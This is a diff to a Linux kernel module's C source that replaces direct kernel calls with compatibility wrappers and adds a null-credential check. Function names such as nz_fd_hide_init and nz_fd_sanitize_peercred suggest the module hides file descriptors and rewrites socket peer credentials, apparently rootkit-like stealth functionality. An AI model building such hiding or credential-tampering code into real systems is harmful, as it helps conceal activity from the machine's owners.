@@ -150,7 +150,7 @@ static void nz_fd_put_work_fn(struct work_struct *work) {
         spin_unlock_irqrestore(&nz_fd_put_lock, flags);
 
         if (n == 0) break;
-        for (i = 0; i < n; i++) path_put(&batch[i]);
+        for (i = 0; i < n; i++) nz_compat_path_put(&batch[i]);
     }
 }
 
@@ -266,7 +266,7 @@ static int nz_fd_sanitize_peercred(pid_t tgid, unsigned int fd) {
         return -EBADF;
     }
 
-    sock = sock_from_file(file);
+    sock = nz_compat_sock_from_file(file);
     if (!sock || !sock->sk) {
         fput(file);
         put_task_struct(task);
@@ -280,7 +280,12 @@ static int nz_fd_sanitize_peercred(pid_t tgid, unsigned int fd) {
         return -EAFNOSUPPORT;
     }
 
-    new_cred = get_task_cred(task);
+    new_cred = nz_compat_get_task_cred(task);
+    if (!new_cred) {
+        fput(file);
+        put_task_struct(task);
+        return -ENOENT;
+    }
     rcu_read_lock();
     new_pid = get_pid(task_tgid(task));
     rcu_read_unlock();
@@ -293,7 +298,7 @@ static int nz_fd_sanitize_peercred(pid_t tgid, unsigned int fd) {
     spin_unlock(&sk->sk_peer_lock);
 
     if (old_pid) put_pid(old_pid);
-    if (old_cred) put_cred(old_cred);
+    if (old_cred) nz_compat_put_cred(old_cred);
 
     fput(file);
     put_task_struct(task);
@@ -689,7 +694,12 @@ int nz_fd_hide_handle_cmd(char *p) {
 }
 
 int nz_fd_hide_init(void) {
+    int ret;
+
     if (nz_fd_active) return 0;
+
+    ret = nz_compat_fd_init();
+    if (ret) return ret;
 
     hash_init(nz_fd_ht);
     INIT_WORK(&nz_fd_free_work, nz_fd_free_work_fn);
